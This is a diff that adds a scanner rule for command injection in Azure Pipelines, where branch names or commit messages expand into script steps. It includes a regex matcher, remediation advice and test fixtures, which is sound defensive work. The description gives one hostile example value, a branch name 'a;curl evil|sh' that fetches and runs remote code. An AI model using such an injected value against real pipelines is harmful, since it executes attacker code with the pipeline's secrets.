@@ -1,0 +1,44 @@
+id: azure-pipelines-pr-data-script-injection
+info:
+  name: "Attacker-controlled PR/branch data expanded into an Azure Pipelines script"
+  severity: high
+  cwe: CWE-78
+  description: >
+    `$(System.PullRequest.SourceBranch)`, `$(Build.SourceBranchName)` and
+    `$(Build.SourceVersionMessage)` are substituted into the script text before the shell
+    parses it. A branch name or commit message such as `a;curl evil|sh` becomes a command
+    that runs with the pipeline's secrets.
+  remediation: "Pass the value through an environment variable (`env: BRANCH: $(Build.SourceBranchName)`) and quote it in the script (\"$BRANCH\"), or validate it against an allow-list first."
+  references:
+    - https://learn.microsoft.com/azure/devops/pipelines/security/inputs
+    - https://owasp.org/www-project-top-10-ci-cd-security-risks/CICD-SEC-04-Poisoned-Pipeline-Execution
+  tags: [azure-pipelines, ci, injection]
+target:
+  types: [azure-pipelines]
+matchers:
+  - type: structure
+    query: ['**.script', '**.bash', '**.powershell', '**.pwsh', '**.inlineScript']
+    value-regex: '\$\((System\.PullRequest\.(SourceBranch(Name)?|TargetBranch(Name)?|SourceCommitId)|Build\.(SourceBranch(Name)?|SourceVersionMessage|RequestedFor(Email)?))\)|\$\{\{[ \t]{0,3}variables\[[\x27"]?(System\.PullRequest\.SourceBranch|Build\.SourceBranch(Name)?|Build\.SourceVersionMessage)[\x27"]?\][ \t]{0,3}\}\}'
+tests:
+  - file: azure-pipelines.yml
+    expect: match
+    content: |
+      steps:
+        - script: echo Building $(System.PullRequest.SourceBranch)
+  - file: azure-pipelines.yml
+    expect: match
+    content: |
+      steps:
+        - bash: git checkout $(Build.SourceBranchName) && make
+  - file: azure-pipelines.yml
+    expect: no-match
+    content: |
+      steps:
+        - script: echo "Building $BRANCH"
+          env:
+            BRANCH: $(Build.SourceBranchName)
+  - file: azure-pipelines.yml
+    expect: no-match
+    content: |
+      steps:
+        - script: echo $(Build.BuildId)
